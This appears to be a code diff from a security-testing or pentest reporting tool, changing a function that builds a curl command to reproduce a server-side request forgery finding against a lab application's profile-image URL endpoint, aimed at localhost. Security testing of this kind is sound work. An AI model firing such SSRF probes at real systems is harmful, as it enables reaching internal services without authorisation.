@@ -181,7 +181,7 @@ def forma_de_ataque(hallazgo: dict) -> dict:
             ],
             "comando": f"curl -s -i -X POST -H \"Cookie: "
                        f"token=<sesion-laboratorio>\" "
-                       f"--data-urlencode "
+                       f"-F "
                        f"\"imageUrl=http://localhost:{puerto}"
                        f"/robots.txt\" {base}/profile/image/url",
             "confirmacion": "La imagen guardada contiene el "
